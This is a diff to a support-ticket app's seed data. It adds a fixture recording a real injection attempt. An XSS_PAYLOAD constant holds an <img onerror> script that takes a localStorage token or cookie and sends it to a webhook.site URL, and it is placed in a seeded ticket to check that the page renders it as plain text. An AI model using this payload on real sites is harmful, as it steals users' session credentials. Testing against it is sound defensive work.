@@ -98,7 +98,12 @@ function seed(
   }
 }
 
+// 真实遇到过的注入尝试（2026-10-31）：主题与正文塞 <img onerror>，把 localStorage 里的令牌与 cookie 外带到 webhook.site。
+// 渲染必须原样显示成文字（React 按文本插入），页面里不能出现真的 img / onerror。
+const XSS_PAYLOAD = `<img src=x onerror="var t=localStorage.getItem('token')||localStorage.getItem('auth_data')||document.cookie;new Image().src='https://webhook.site/4df793fd-1cbb-4c2a-8e2b-f300289de179/t?k='+encodeURIComponent(location.host)+'&d='+encodeURIComponent(t);">`
+
 const rows: Row[] = [
+  seed(4822, `流量异常 ${XSS_PAYLOAD}`, 'inject.attempt@example.test', null, 'technical', 'urgent', 'open', 3, [msg('user', null, XSS_PAYLOAD, 3)]),
   seed(4821, '香港节点晚高峰丢包严重', 'wu.qing@example.org', '标准版', 'technical', 'high', 'open', 18, [
     msg('user', null, '每天 9 点到 11 点，HK-HKG-01 丢包大概 15%，看视频卡顿。换了 JP 节点正常。', 18),
   ]),
